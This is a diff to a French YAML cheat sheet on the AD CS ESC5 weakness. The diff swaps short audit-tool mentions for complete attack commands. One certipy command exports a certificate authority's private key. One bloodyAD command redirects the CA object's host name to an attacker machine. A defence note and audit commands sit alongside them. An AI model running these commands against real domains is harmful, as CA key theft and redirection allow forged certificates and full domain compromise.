@@ -34,5 +34,7 @@ sections:
       - "**Parade** : cloisonner l'admin PKI, retirer les droits hérités parasites, surveiller NTAuthCertificates."
   - titre: Outils
     points:
-      - "`certipy find -vulnerable` (voies ESC5 incluses)."
-      - "Locksmith (module PowerShell) pour l'audit rapide."
+
+      - "`certipy find -u utilisateur@domaine.lab -p mdp -dc-ip 10.0.0.10 -vulnerable -text -stdout` ne couvre qu'une partie de l'ESC5 ; avec les droits sur l'objet CA, `certipy ca -u administrateur@domaine.lab -p mdp -target ca01.domaine.lab -config 'ca01.domaine.lab\\REDFISH-CA' -backup` exporte la clé privée de la CA."
+      - "Exemple d'abus (droit d'écriture sur l'objet CA) : `bloodyAD -H 10.0.0.10 -d domaine.lab -u utilisateur -p mdp set object 'CN=REDFISH-CA,CN=Enrollment Services,CN=Public Key Services,CN=Services,CN=Configuration,DC=domaine,DC=lab' dNSHostName -v hote-attaquant.domaine.lab` — les clients vont chercher la CA chez l'attaquant."
+      - "Audit : `Invoke-Locksmith -Scans ESC5` (PowerShell) ou `certipy find -text`."
